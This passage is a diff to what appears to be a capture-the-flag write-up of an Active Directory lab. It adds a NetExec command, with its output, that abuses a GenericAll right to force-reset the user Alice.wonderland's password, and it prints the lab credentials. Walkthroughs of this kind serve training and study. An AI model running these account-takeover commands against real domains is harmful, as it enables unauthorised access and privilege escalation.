@@ -69,6 +69,32 @@ LDAP        10.1.237.141    389    DC01             Resolved collection methods:
 LDAP        10.1.237.141    389    DC01             Done in 1M 5S
 LDAP        10.1.237.141    389    DC01             Compressing output into /home/kali/.nxc/logs/DC01_10.1.237.141_2026-12-29_212037_bloodhound.zip
 ```
+
+#### General All
+![](assets/Pasted%20image%2020261229212803.png)
+
+#### Force Change Alice.wonderland's Password
+
+```
+nxc smb "$IP" -u "$USER" -p "$PASS" -M change-password -o USER="$TUSER" NEWPASS=NewPass123!
+/usr/lib/python3/dist-packages/lsassy/impacketfile.py:90: SyntaxWarning: 'return' in a 'finally' block
+  return True
+SMB         10.1.237.141    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hack.smarter) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         10.1.237.141    445    DC01             [+] hack.smarter\bob.ross:137Password123!@# 
+SMB         10.1.237.141    445    DC01             [-] Provided Neo4J credentials (neo4j:bloodhoundcommunityedition) are not valid.
+CHANGE-P... 10.1.237.141    445    DC01             [+] Successfully changed password for Alice.wonderland
+
+```
+
+DOMAIN=hack.smarter
+IP=10.1.237.141
+USER=Alice.wonderland
+PASS='NewPass123!'
+
+#### Get the remote privilege
+
+![](assets/Pasted%20image%2020261229213158.png)
+
 ## Initial Access 
 
 ## Post Exploitation 
